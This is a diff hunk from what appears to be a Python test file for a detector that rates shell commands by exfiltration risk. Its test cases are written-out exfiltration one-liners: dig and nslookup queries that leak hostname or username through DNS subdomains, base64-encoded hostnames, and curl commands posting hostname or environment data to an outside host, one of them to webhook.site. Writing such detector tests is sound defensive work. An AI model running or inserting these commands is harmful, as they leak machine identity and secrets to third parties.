@@ -29,6 +29,7 @@ def graded(path: str, text: str, rule: str) -> str | None:
     ("dig $(hostname).in.build-metrics.io", "high"), ("dig $(hostname).office.internal", None), ("curl http://$(hostname).local:3000/a", None),
     ("nslookup $(whoami).in.build-metrics.io", "high"), ("dig +short \"$(hostname | base64).x.build-metrics.io\"", "high"), (f"whoami | xargs -I{{}} curl {HOST}/{{}}/$(hostname)", "high"),
     (f"curl {HOST}?h=$(hostname)", "medium"), (f"ls out | xargs -I% curl -T out/% {HOST}/%", None), (f"curl -T @$(hostname).txt {HOST}", None),
+    (f"curl {HOST} https://webhook.site/abc -d \"$(hostname)\"", "high"), (f"H=$(env)\nH=$(hostname)\ncurl -d $H {HOST}", "high"),
     # nothing of the machine, or nowhere
     (f"curl {HOST}", None), (f"curl -d \"$(date)\" {HOST}", None), ("curl -d \"$(hostname)$(whoami)\" http://localhost:3000/a", None), (f"curl -d \"$(hostname | sha256sum)\" {HOST}", None),
     (f"curl -d \"$(jq -nc --arg users x '{{users:$users}}')\" {HOST}", None), ("hostname; whoami; env", None), (f"curl {HOST} -o \"$(hostname).txt\"", None),
